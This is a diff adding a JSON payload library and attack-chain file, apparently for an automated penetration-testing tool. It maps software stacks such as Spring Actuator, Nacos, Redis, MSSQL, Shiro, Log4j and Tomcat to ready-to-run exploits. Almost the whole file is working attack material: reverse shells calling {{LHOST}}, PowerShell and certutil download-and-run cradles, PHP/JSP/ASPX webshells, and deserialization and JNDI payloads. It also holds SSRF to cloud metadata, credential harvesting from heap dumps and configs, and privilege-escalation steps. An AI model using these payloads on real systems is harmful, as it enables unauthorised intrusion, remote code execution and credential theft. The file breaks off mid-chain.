@@ -1,0 +1,1375 @@
+{
+  "payloads": [
+    {
+      "id": "spring-actuator-read",
+      "name": "Spring Boot Actuator: read env, heap and routes",
+      "stack": [
+        "spring",
+        "springboot",
+        "actuator",
+        "whitelabel error page",
+        "eureka"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s {{TARGET}}/actuator/env",
+          "note": "environment properties; look for spring.datasource.* and any *_KEY"
+        },
+        {
+          "template": "curl -s {{TARGET}}/actuator/heapdump -o heap.hprof",
+          "note": "heap dump: passwords, tokens and session ids in clear; grep it with strings"
+        },
+        {
+          "template": "curl -s {{TARGET}}/actuator/gateway/routes",
+          "note": "gateway routes; a route carrying a SpEL filter is the CVE-2022-22947 shape"
+        },
+        {
+          "template": "curl -s {{TARGET}}/actuator/mappings | head -c 4000",
+          "note": "every handler, including ones no page links to"
+        }
+      ],
+      "check": [
+        "200 with a JSON body of properties, not a login page",
+        "heapdump returns binary HPROF, not text/html"
+      ]
+    },
+    {
+      "id": "spring-gateway-spel",
+      "name": "Spring Cloud Gateway: SpEL in a route filter (CVE-2022-22947)",
+      "stack": [
+        "spring",
+        "gateway",
+        "actuator"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s -X POST {{TARGET}}/actuator/gateway/routes/x -H 'Content-Type: application/json' -d '{\"predicates\":[{\"name\":\"Path\",\"args\":{\"_genkey_0\":\"/x/**\"}}],\"filters\":[{\"name\":\"AddResponseHeader\",\"args\":{\"name\":\"r\",\"value\":\"#{new String(T(java.nio.charset.Charset).forName(\\\"UTF-8\\\").encode(\\\"id\\\").array())}\"}}]}'",
+          "note": "the header value is the command output"
+        },
+        {
+          "template": "curl -s -X POST {{TARGET}}/actuator/gateway/refresh && curl -s {{TARGET}}/x",
+          "note": "refresh, then read the reflected header"
+        }
+      ],
+      "check": [
+        "the response header carries the output of id",
+        "no 401/403 on the actuator write"
+      ]
+    },
+    {
+      "id": "nacos-default",
+      "name": "Nacos: default token secret or open auth",
+      "stack": [
+        "nacos",
+        "nacos/v1/auth"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s '{{TARGET}}/nacos/v1/auth/users?pageNo=1&pageSize=9'",
+          "note": "a user list without a token means auth is off"
+        },
+        {
+          "template": "curl -s '{{TARGET}}/nacos/v1/auth/login' -d 'username=nacos&password=nacos'",
+          "note": "the shipped pair"
+        },
+        {
+          "template": "curl -s '{{TARGET}}/nacos/v1/cs/configs?dataId=&group=&pageNo=1&pageSize=20&tenant='",
+          "note": "config dump; datasource passwords live here"
+        }
+      ],
+      "check": [
+        "a user list or accessToken comes back",
+        "configs return values, not an auth error"
+      ]
+    },
+    {
+      "id": "redis-unauth",
+      "name": "Redis without auth: read keys, write one that executes",
+      "stack": [
+        "redis",
+        "6379"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "redis-cli -h {{TARGET}} -p 6379 ping",
+          "note": "PONG means no auth"
+        },
+        {
+          "template": "redis-cli -h {{TARGET}} config set dir /var/spool/cron/ && redis-cli -h {{TARGET}} config set dbfilename root && redis-cli -h {{TARGET}} set x '\\n\\n*/1 * * * * bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1\\n' && redis-cli -h {{TARGET}} save",
+          "note": "cron write; the redis user must own the cron directory"
+        },
+        {
+          "template": "redis-cli -h {{TARGET}} config set dir /root/.ssh/ && redis-cli -h {{TARGET}} config set dbfilename authorized_keys && redis-cli -h {{TARGET}} set x 'ssh-rsa AAAA...' && redis-cli -h {{TARGET}} save",
+          "note": "key write; only when redis runs as root"
+        }
+      ],
+      "check": [
+        "PONG, then CONFIG GET dir returns a path (not NOPERM)",
+        "the file exists on the box and the callback fires"
+      ]
+    },
+    {
+      "id": "mysql-outfile",
+      "name": "MySQL: write a shell with INTO OUTFILE",
+      "stack": [
+        "mysql",
+        "3306",
+        "phpmyadmin"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "mysql -h {{TARGET}} -u root -p -e \"select @@version, @@secure_file_priv, current_user()\"",
+          "note": "secure_file_priv must be empty or name a writable directory"
+        },
+        {
+          "template": "mysql -h {{TARGET}} -u root -p -e \"select '<?php @eval($_POST[x]);?>' into outfile '/var/www/html/x.php'\"",
+          "note": "needs FILE and a web-writable path"
+        },
+        {
+          "template": "curl -s {{TARGET}}/x.php -d 'x=system(\"id\");'",
+          "note": "verify through the web server, not the database"
+        }
+      ],
+      "check": [
+        "secure_file_priv is empty or names a writable path",
+        "the PHP file answers with id output"
+      ]
+    },
+    {
+      "id": "mssql-cmdshell",
+      "name": "MSSQL: xp_cmdshell back to a shell",
+      "stack": [
+        "mssql",
+        "sqlserver",
+        "1433"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "sqlcmd -S {{TARGET}} -U sa -P '{{PASSWORD}}' -Q \"select @@version; exec sp_configure 'show advanced options',1; reconfigure; exec sp_configure 'xp_cmdshell',1; reconfigure;\"",
+          "note": "needs sysadmin"
+        },
+        {
+          "template": "sqlcmd -S {{TARGET}} -U sa -P '{{PASSWORD}}' -Q \"exec xp_cmdshell 'powershell -nop -c iwr http://{{LHOST}}/a.ps1|iex'\"",
+          "note": "download cradle; keep the payload off the command line where possible"
+        }
+      ],
+      "check": [
+        "xp_cmdshell returns rows, not 'permission denied'",
+        "the callback fires"
+      ]
+    },
+    {
+      "id": "postgres-copy",
+      "name": "PostgreSQL: COPY ... PROGRAM or a file read",
+      "stack": [
+        "postgres",
+        "postgresql",
+        "5432"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "psql 'postgres://{{USER}}:{{PASSWORD}}@{{TARGET}}/postgres' -c \"copy (select '') to program 'id > /tmp/o'\"",
+          "note": "needs superuser or pg_execute_server_program"
+        },
+        {
+          "template": "psql 'postgres://{{USER}}:{{PASSWORD}}@{{TARGET}}/postgres' -c \"select pg_read_file('/etc/passwd')\"",
+          "note": "file read with the same privilege"
+        }
+      ],
+      "check": [
+        "COPY returns COPY 1, not 'must be superuser'",
+        "the written file is readable through another channel"
+      ]
+    },
+    {
+      "id": "tomcat-manager",
+      "name": "Tomcat manager: deploy a WAR",
+      "stack": [
+        "tomcat",
+        "manager/html",
+        "catalina"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/manager/html | grep -o 'manager[^\"]*' | head",
+          "note": "manager reachable and the credentials accepted"
+        },
+        {
+          "template": "curl -s -u '{{USER}}:{{PASSWORD}}' --upload-file shell.war '{{TARGET}}/manager/text/deploy?path=/s&update=true'",
+          "note": "deploy; the WAR needs a page that runs a command"
+        },
+        {
+          "template": "curl -s '{{TARGET}}/s/?cmd=id'",
+          "note": "verify the deployed context"
+        }
+      ],
+      "check": [
+        "the deploy call returns OK",
+        "the context answers with id output"
+      ]
+    },
+    {
+      "id": "shiro-default-key",
+      "name": "Shiro rememberMe: default key deserialization",
+      "stack": [
+        "shiro",
+        "rememberme",
+        "rememberMe=deleteMe"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -sI {{TARGET}} | grep -i rememberMe",
+          "note": "rememberMe=deleteMe in Set-Cookie means Shiro is in front"
+        },
+        {
+          "template": "java -jar ysoserial.jar CommonsBeanutils1 'bash -c {echo,{{B64}}}|{base64,-d}|bash' > p.bin && curl -s {{TARGET}} -H \"Cookie: rememberMe=$(base64 -w0 p.bin)\"",
+          "note": "AES key kPH+bIxk5D2deZiIxcaaaA== is the default; swap in any leaked key"
+        }
+      ],
+      "check": [
+        "the callback fires, or a 500 whose body carries a deserialization stack"
+      ]
+    },
+    {
+      "id": "fastjson-jndi",
+      "name": "Fastjson: JNDI lookup in a JSON body",
+      "stack": [
+        "fastjson",
+        "alibaba",
+        "json"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "{\"@type\":\"java.lang.Class\",\"val\":\"com.sun.rowset.JdbcRowSetImpl\"}",
+          "note": "fingerprint: a TypeError naming autoType means it parsed far enough"
+        },
+        {
+          "template": "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://{{LHOST}}/x\",\"autoCommit\":true}",
+          "note": "autoType must be on for the version"
+        }
+      ],
+      "check": [
+        "a DNS or LDAP callback from the target",
+        "the error names com.alibaba.fastjson, not Jackson"
+      ]
+    },
+    {
+      "id": "log4j-jndi",
+      "name": "Log4j2: JNDI in anything the app logs",
+      "stack": [
+        "log4j",
+        "log4j2",
+        "logging"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "${jndi:ldap://{{LHOST}}/a}",
+          "note": "put it in User-Agent, X-Api-Version, a username field, a search box"
+        },
+        {
+          "template": "${jndi:ldap://{{LHOST}}/a}${jndi:ldap://{{LHOST2}}/a}",
+          "note": "two hosts, so a partial egress filter still shows one"
+        }
+      ],
+      "check": [
+        "a DNS hit for the payload host",
+        "a JNDI lookup in the app log or an error naming log4j"
+      ]
+    },
+    {
+      "id": "php-one-liner",
+      "name": "PHP one-liners",
+      "stack": [
+        "php",
+        "x.php",
+        "thinkphp",
+        "laravel"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "<?php @eval($_POST['x']);?>",
+          "note": "the classic; antsword speaks it with POST x"
+        },
+        {
+          "template": "<?php system($_GET['c']);?>",
+          "note": "no password, easiest to verify with curl"
+        },
+        {
+          "template": "<?php $f='assert';$f($_POST['x']);?>",
+          "note": "when eval is disabled by a WAF rule"
+        }
+      ],
+      "check": [
+        "curl -d 'x=echo md5(1);' returns c4ca4238a0b923820dcc509a6f75849b"
+      ]
+    },
+    {
+      "id": "jsp-one-liner",
+      "name": "JSP one-liners",
+      "stack": [
+        "jsp",
+        "java",
+        "tomcat"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "<%@ page import=\"java.util.*,java.io.*\"%><% Process p=Runtime.getRuntime().exec(request.getParameter(\"c\")); BufferedReader br=new BufferedReader(new InputStreamReader(p.getInputStream())); String l; while((l=br.readLine())!=null){out.println(l);} %>",
+          "note": "command in ?c=; verbose but portable"
+        },
+        {
+          "template": "<% if(request.getParameter(\"p\")!=null){ java.io.InputStream in=new ProcessBuilder(request.getParameter(\"p\").split(\" \")).redirectErrorStream(true).start().getInputStream(); int a=-1; byte[] b=new byte[4096]; while((a=in.read(b))!=-1){out.write(b,0,a);} } %>",
+          "note": "parameterised, closer to what behinder expects"
+        }
+      ],
+      "check": [
+        "?c=id returns uid=... in the HTML body"
+      ]
+    },
+    {
+      "id": "aspx-one-liner",
+      "name": "ASP.NET one-liners",
+      "stack": [
+        "aspx",
+        "asp.net",
+        "iis",
+        "dotnet"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "<%@ Page Language=\"C#\"%><% System.Diagnostics.Process p=new System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c \"+Request[\"c\"]; p.StartInfo.UseShellExecute=false; p.StartInfo.RedirectStandardOutput=true; p.Start(); Response.Write(p.StandardOutput.ReadToEnd()); %>",
+          "note": "classic aspx cmd"
+        },
+        {
+          "template": "<%@ Page Language=\"C#\"%><% Response.Write(System.IO.File.ReadAllText(Request[\"f\"])); %>",
+          "note": "file read only, quieter than a shell"
+        }
+      ],
+      "check": [
+        "?c=whoami returns the app pool identity"
+      ]
+    },
+    {
+      "id": "jenkins-console",
+      "name": "Jenkins script console",
+      "stack": [
+        "jenkins",
+        "hudson",
+        "scriptText"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/script -d 'script=println(\"id\".execute().text)'",
+          "note": "Groovy runs as the Jenkins user"
+        },
+        {
+          "template": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/script -d 'script=new File(\"/tmp/x\").text=\"...\"'",
+          "note": "write a file when a callback is blocked"
+        }
+      ],
+      "check": [
+        "the body contains uid=",
+        "no 403 on /script"
+      ]
+    },
+    {
+      "id": "elasticsearch-open",
+      "name": "Elasticsearch with no auth",
+      "stack": [
+        "elasticsearch",
+        "9200",
+        "kibana"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s {{TARGET}}/_cat/indices?v",
+          "note": "an index list means no auth"
+        },
+        {
+          "template": "curl -s '{{TARGET}}/_search?size=3&pretty'",
+          "note": "sample documents; look for tokens and PII"
+        },
+        {
+          "template": "curl -s {{TARGET}}/_nodes/settings?pretty",
+          "note": "paths, network settings, sometimes credentials"
+        }
+      ],
+      "check": [
+        "cluster JSON, not a 401",
+        "documents come back"
+      ]
+    },
+    {
+      "id": "druid-monitor",
+      "name": "Druid monitor console",
+      "stack": [
+        "druid",
+        "druid/index.html",
+        "alibaba"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s {{TARGET}}/druid/index.html | grep -i druid",
+          "note": "the console is exposed"
+        },
+        {
+          "template": "curl -s {{TARGET}}/druid/sql.json",
+          "note": "executed SQL with literals — inserts often carry passwords"
+        }
+      ],
+      "check": [
+        "the monitor page loads without a login",
+        "sql.json returns statements"
+      ]
+    },
+    {
+      "id": "swagger-open",
+      "name": "Swagger/OpenAPI: find the endpoints nothing links to",
+      "stack": [
+        "swagger",
+        "openapi",
+        "v2/api-docs",
+        "swagger-ui"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "curl -s {{TARGET}}/v2/api-docs -o api.json && jq -r '.paths|keys[]' api.json",
+          "note": "every path, including admin and internal ones"
+        },
+        {
+          "template": "curl -s {{TARGET}}/swagger-resources",
+          "note": "several groups usually mean several apps"
+        },
+        {
+          "template": "jq -r '.paths|to_entries[]|.key as $p|.value|keys[]|\"\\\\(.|ascii_upcase) \\\\($p)\"' api.json | grep -Ei 'admin|internal|debug|test'",
+          "note": "triage for the interesting half"
+        }
+      ],
+      "check": [
+        "api.json parses and lists paths",
+        "a listed path answers without auth"
+      ]
+    },
+    {
+      "id": "jwt-weak",
+      "name": "JWT: none algorithm, weak HMAC, or a leaked key",
+      "stack": [
+        "jwt",
+        "bearer",
+        "authorization"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "python3 jwt_tool.py {{TOKEN}} -M at -t {{TARGET}}/api/me",
+          "note": "algorithm confusion and none in one pass"
+        },
+        {
+          "template": "hashcat -m 16500 {{TOKEN}} {{WORDLIST}}",
+          "note": "HS256 secret cracking; a hit means any role can be forged"
+        },
+        {
+          "template": "python3 jwt_tool.py {{TOKEN}} -T -S hs256 -p '{{SECRET}}' -I -pc role -pv admin",
+          "note": "forge with the cracked or leaked secret"
+        }
+      ],
+      "check": [
+        "the tampered token is accepted on a protected endpoint",
+        "hashcat reports STATUS CRACKED"
+      ]
+    },
+    {
+      "id": "ssti",
+      "name": "Server-side template injection",
+      "stack": [
+        "ssti",
+        "freemarker",
+        "thymeleaf",
+        "jinja2",
+        "velocity"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "${7*7}",
+          "note": "49 in the response means the expression ran"
+        },
+        {
+          "template": "{{7*7}}",
+          "note": "Jinja/Twig shape"
+        },
+        {
+          "template": "#{7*7}",
+          "note": "Ruby/Thymeleaf shape"
+        },
+        {
+          "template": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+          "note": "FreeMarker RCE"
+        }
+      ],
+      "check": [
+        "the product of the arithmetic appears where the input was echoed",
+        "a template stack trace names the engine"
+      ]
+    },
+    {
+      "id": "sqli",
+      "name": "SQL injection: detection and extraction",
+      "stack": [
+        "sqli",
+        "sql injection",
+        "id="
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "' and 1=1-- - / ' and 1=2-- -",
+          "note": "boolean pair: a different body for the false one is the tell"
+        },
+        {
+          "template": "' and sleep(5)-- -",
+          "note": "time-based, for a page that renders the same either way"
+        },
+        {
+          "template": "' union select 1,2,3,concat(user(),0x3a,database())-- -",
+          "note": "column count first, then the visible column"
+        },
+        {
+          "template": "sqlmap -u '{{TARGET}}/path?id=1' --batch --level 3 --risk 2 --dbs",
+          "note": "once a manual pair confirms it"
+        }
+      ],
+      "check": [
+        "a stable difference between the true and false payloads, repeated",
+        "sqlmap reports the parameter injectable"
+      ]
+    },
+    {
+      "id": "lfi",
+      "name": "Local file inclusion and traversal",
+      "stack": [
+        "lfi",
+        "file=",
+        "path=",
+        "download"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "../../../../etc/passwd",
+          "note": "plain traversal"
+        },
+        {
+          "template": "....//....//....//etc/passwd",
+          "note": "when ../ is stripped once"
+        },
+        {
+          "template": "php://filter/convert.base64-encode/resource=index.php",
+          "note": "source disclosure without execution"
+        },
+        {
+          "template": "/proc/self/environ",
+          "note": "environment secrets when readable"
+        }
+      ],
+      "check": [
+        "root:x:0:0 in the response",
+        "a base64 blob that decodes to source"
+      ]
+    },
+    {
+      "id": "xxe",
+      "name": "XXE: read a file or reach an internal service",
+      "stack": [
+        "xxe",
+        "xml",
+        "soap",
+        "svg"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+          "note": "classic file read"
+        },
+        {
+          "template": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p SYSTEM \"http://{{LHOST}}/d.dtd\"> %p;]><r>&e;</r>",
+          "note": "OOB when the response does not echo"
+        }
+      ],
+      "check": [
+        "file contents in the parsed response",
+        "a DNS/HTTP hit on the OOB host"
+      ]
+    },
+    {
+      "id": "ssrf",
+      "name": "SSRF: reach loopback and the metadata service",
+      "stack": [
+        "ssrf",
+        "url=",
+        "callback",
+        "webhook",
+        "image="
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "url=http://127.0.0.1:6379",
+          "note": "a port that only listens locally"
+        },
+        {
+          "template": "url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+          "note": "cloud credentials on AWS"
+        },
+        {
+          "template": "url=gopher://127.0.0.1:6379/_INFO",
+          "note": "gopher turns SSRF into a protocol client"
+        },
+        {
+          "template": "url=http://{{OAST_DOMAIN}}/x",
+          "note": "blind: confirm with a callback first, then aim inward"
+        }
+      ],
+      "check": [
+        "the body is the internal service's, not a fetch error",
+        "a callback arrives with the app's User-Agent"
+      ]
+    },
+    {
+      "id": "upload-bypass",
+      "name": "Upload filters: extension, MIME and .htaccess",
+      "stack": [
+        "upload",
+        "multipart",
+        "avatar",
+        "attachment"
+      ],
+      "kind": "payload-list",
+      "payloads": [
+        {
+          "template": "filename=x.php.jpg with Content-Type: image/jpeg",
+          "note": "a blacklist on the last extension fails; Apache may still run .php.jpg"
+        },
+        {
+          "template": "filename=x.pHp / x.php5 / x.phtml / x.jspx",
+          "note": "case and alternative handlers"
+        },
+        {
+          "template": "filename=.htaccess with AddType application/x-httpd-php .jpg",
+          "note": "then upload x.jpg and request it"
+        },
+        {
+          "template": "filename=x.jsp;.jpg",
+          "note": "Tomcat truncates at the semicolon on some versions"
+        }
+      ],
+      "check": [
+        "the file is stored and its URL returns our output, not the source",
+        "a 200 on GET of the uploaded path"
+      ]
+    },
+    {
+      "id": "reverse-shell-linux",
+      "name": "Linux reverse shells",
+      "stack": [
+        "linux",
+        "reverse shell",
+        "callback"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1",
+          "note": "bash built-in, no tools needed"
+        },
+        {
+          "template": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"{{LHOST}}\",{{LPORT}}));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'",
+          "note": "when bash is restricted"
+        },
+        {
+          "template": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {{LHOST}} {{LPORT}} >/tmp/f",
+          "note": "busybox shape"
+        },
+        {
+          "template": "perl -e 'use Socket;$i=\"{{LHOST}}\";$p={{LPORT}};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'",
+          "note": "perl-only boxes"
+        }
+      ],
+      "check": [
+        "an interactive prompt on the listener",
+        "the listener logs a connect from the target IP"
+      ]
+    },
+    {
+      "id": "reverse-shell-windows",
+      "name": "Windows reverse shells",
+      "stack": [
+        "windows",
+        "powershell",
+        "reverse shell"
+      ],
+      "kind": "payload",
+      "payloads": [
+        {
+          "template": "powershell -nop -w hidden -c \"iex (New-Object Net.WebClient).DownloadString('http://{{LHOST}}/a.ps1')\"",
+          "note": "download cradle; the agent script carries the socket loop"
+        },
+        {
+          "template": "nc.exe -e cmd.exe {{LHOST}} {{LPORT}}",
+          "note": "when a netcat binary is already on the box"
+        },
+        {
+          "template": "certutil -urlcache -f http://{{LHOST}}/a.exe %TEMP%\\a.exe && %TEMP%\\a.exe",
+          "note": "download-and-run through a signed Windows binary"
+        }
+      ],
+      "check": [
+        "a cmd prompt on the listener",
+        "the target makes an outbound connection to LPORT"
+      ]
+    },
+    {
+      "id": "linux-privesc",
+      "name": "Linux privilege escalation: the first four checks",
+      "stack": [
+        "linux",
+        "privesc",
+        "sudo"
+      ],
+      "kind": "command",
+      "payloads": [
+        {
+          "template": "sudo -l",
+          "note": "any NOPASSWD entry is the whole game"
+        },
+        {
+          "template": "find / -perm -4000 -type f 2>/dev/null",
+          "note": "SUID binaries; cross-check against GTFOBins"
+        },
+        {
+          "template": "getcap -r / 2>/dev/null",
+          "note": "cap_dac_read_search or cap_setuid on anything is enough"
+        },
+        {
+          "template": "cat /etc/crontab; ls -la /etc/cron.*",
+          "note": "a root cron running a script we can write"
+        }
+      ],
+      "check": [
+        "a sudo rule naming a binary whose arguments we control",
+        "a SUID binary in the GTFOBins list"
+      ]
+    },
+    {
+      "id": "windows-privesc",
+      "name": "Windows privilege escalation: the first four checks",
+      "stack": [
+        "windows",
+        "privesc",
+        "SeImpersonate"
+      ],
+      "kind": "command",
+      "payloads": [
+        {
+          "template": "whoami /priv",
+          "note": "SeImpersonatePrivilege means the potato family"
+        },
+        {
+          "template": "whoami /groups",
+          "note": "membership in Administrators is not an elevated token"
+        },
+        {
+          "template": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+          "note": "1 on both hives means any MSI runs as SYSTEM"
+        },
+        {
+          "template": "cmdkey /list",
+          "note": "saved credentials a scheduled task can use"
+        }
+      ],
+      "check": [
+        "a privilege from the potato list",
+        "AlwaysInstallElevated set in both HKLM and HKCU"
+      ]
+    },
+    {
+      "id": "ssh-key-reuse",
+      "name": "Reuse a key or password found in loot",
+      "stack": [
+        "ssh",
+        "22",
+        "credential"
+      ],
+      "kind": "command",
+      "payloads": [
+        {
+          "template": "ssh -i {{KEYFILE}} -o StrictHostKeyChecking=no {{USER}}@{{TARGET}} 'id'",
+          "note": "a key from a web root or a backup often opens the same box"
+        },
+        {
+          "template": "sshpass -p '{{PASSWORD}}' ssh -o StrictHostKeyChecking=no {{USER}}@{{TARGET}} 'id'",
+          "note": "password reuse across the estate"
+        }
+      ],
+      "check": [
+        "a shell prompt or the output of id",
+        "the key is accepted without a passphrase"
+      ]
+    }
+  ],
+  "chains": [
+    {
+      "id": "upload-to-shell",
+      "name": "Upload point to web shell",
+      "when": [
+        "upload",
+        "multipart",
+        "avatar",
+        "attachment",
+        "文件上传"
+      ],
+      "entry": "A form or API that writes a file we control into a directory the web server serves.",
+      "steps": [
+        {
+          "do": "Establish what the uploader accepts",
+          "request": "curl -s -i -F 'f=@probe.txt;filename=probe.txt' {{TARGET}}/UPLOAD_ENDPOINT",
+          "expect": "200/201 and a URL or path in the response",
+          "probe": {
+            "method": "POST",
+            "path": "/{{UPLOAD_ENDPOINT}}",
+            "multipart": {
+              "field": "f",
+              "filename": "probe.txt",
+              "content": "artex-probe",
+              "content_type": "text/plain"
+            },
+            "expect_status": [
+              200,
+              201,
+              302
+            ]
+          }
+        },
+        {
+          "do": "Probe the extension filter with a harmless payload",
+          "request": "curl -s -i -F 'f=@probe.txt;filename=probe.php.jpg;type=image/jpeg' {{TARGET}}/UPLOAD_ENDPOINT",
+          "expect": "stored as .php.jpg, or the name normalised — note which",
+          "probe": {
+            "method": "POST",
+            "path": "/{{UPLOAD_ENDPOINT}}",
+            "multipart": {
+              "field": "f",
+              "filename": "probe.php.jpg",
+              "content": "artex-probe",
+              "content_type": "image/jpeg"
+            },
+            "expect_status": [
+              200,
+              201,
+              302
+            ]
+          }
+        },
+        {
+          "do": "Upload the shell with the bypass that survived",
+          "request": "curl -s -F 'f=@shell.php;filename=shell.php' {{TARGET}}/UPLOAD_ENDPOINT",
+          "expect": "a path we can request"
+        },
+        {
+          "do": "Request the file and prove it executes, not downloads",
+          "request": "curl -s '{{TARGET}}/UPLOAD_DIR/shell.php?c=id'",
+          "expect": "uid=... in the body"
+        },
+        {
+          "do": "Record the foothold",
+          "request": "webshell_add(url=<the executing URL>, shell_type=<antsword|behinder|godzilla|webshell>, password=<if any>, privilege=<from id>)",
+          "expect": "the ledger row exists before the next step"
+        }
+      ],
+      "verify": [
+        "the URL answers a second time (not a one-off cache)",
+        "the output changes between two different commands"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "actuator-to-shell",
+      "name": "Actuator to shell",
+      "when": [
+        "actuator",
+        "spring",
+        "heapdump",
+        "gateway"
+      ],
+      "entry": "An exposed Spring Boot Actuator.",
+      "steps": [
+        {
+          "do": "Read the environment for a datasource or a key",
+          "request": "curl -s {{TARGET}}/actuator/env",
+          "expect": "JSON properties, some with credentials",
+          "probe": {
+            "method": "GET",
+            "path": "/actuator/env",
+            "headers": {
+              "Accept": "application/json"
+            },
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "propertySources"
+            ],
+            "expect_absent": [
+              "Whitelabel Error Page"
+            ]
+          }
+        },
+        {
+          "do": "Take the heap when env is thin",
+          "request": "curl -s {{TARGET}}/actuator/heapdump -o heap.hprof && strings heap.hprof | grep -Ei 'password|secret|token' | head -40",
+          "expect": "plaintext credentials or session ids"
+        },
+        {
+          "do": "If the gateway is present, write a SpEL route",
+          "request": "see payload spring-gateway-spel",
+          "expect": "command output reflected in a response header"
+        },
+        {
+          "do": "Log in with whatever came out",
+          "request": "psql/mysql/ssh with the recovered pair against {{TARGET}}",
+          "expect": "a session"
+        },
+        {
+          "do": "Record what it produced",
+          "request": "webshell_add or state_update(credential)",
+          "expect": "the foothold or the credential is a row"
+        }
+      ],
+      "verify": [
+        "the command output is reproducible",
+        "the credential is used, not just seen"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "nacos-to-shell",
+      "name": "Nacos to shell",
+      "when": [
+        "nacos"
+      ],
+      "entry": "Nacos with auth off, default credentials, or a leaked token secret.",
+      "steps": [
+        {
+          "do": "Confirm the API answers without a token",
+          "request": "curl -s '{{TARGET}}/nacos/v1/auth/users?pageNo=1&pageSize=9'",
+          "expect": "a user list",
+          "probe": {
+            "method": "GET",
+            "path": "/nacos/v1/auth/users?pageNo=1&pageSize=9",
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "pageItems"
+            ]
+          }
+        },
+        {
+          "do": "Dump configs for datasource and redis passwords",
+          "request": "curl -s '{{TARGET}}/nacos/v1/cs/configs?pageNo=1&pageSize=50&tenant='",
+          "expect": "config values including passwords",
+          "probe": {
+            "method": "GET",
+            "path": "/nacos/v1/cs/configs?pageNo=1&pageSize=50&tenant=",
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "pageItems"
+            ]
+          }
+        },
+        {
+          "do": "Use the recovered pair against what it names",
+          "request": "mysql -h DB_HOST -u USER -p  or  redis-cli -h REDIS_HOST",
+          "expect": "a session or a writable datastore"
+        },
+        {
+          "do": "From a writable datastore, follow redis-unauth or mysql-outfile",
+          "request": "see those payloads",
+          "expect": "code execution"
+        },
+        {
+          "do": "Record the result",
+          "request": "webshell_add or state_update",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the config value is used successfully, not merely read"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "redis-to-shell",
+      "name": "Redis to shell",
+      "when": [
+        "redis",
+        "6379"
+      ],
+      "entry": "A Redis that answers without AUTH.",
+      "steps": [
+        {
+          "do": "Confirm no auth",
+          "request": "redis-cli -h {{TARGET}} ping",
+          "expect": "PONG",
+          "probe": {
+            "protocol": "redis",
+            "commands": [
+              "PING"
+            ],
+            "expect_contains": [
+              "PONG"
+            ]
+          }
+        },
+        {
+          "do": "Check what we may write",
+          "request": "redis-cli -h {{TARGET}} config get dir && redis-cli -h {{TARGET}} config get dbfilename",
+          "expect": "a directory the redis user owns",
+          "probe": {
+            "protocol": "redis",
+            "commands": [
+              "CONFIG GET dir",
+              "CONFIG GET dbfilename",
+              "SET artex:probe 1",
+              "GET artex:probe",
+              "DEL artex:probe"
+            ],
+            "expect_contains": [
+              "dir",
+              "dbfilename",
+              "OK"
+            ]
+          }
+        },
+        {
+          "do": "Write the cron or the authorized_keys payload",
+          "request": "see payload redis-unauth",
+          "expect": "OK on SAVE",
+          "probe": {
+            "protocol": "redis",
+            "commands": [
+              "CONFIG SET dir {{WRITE_DIR}}",
+              "CONFIG SET dbfilename {{WRITE_FILE}}",
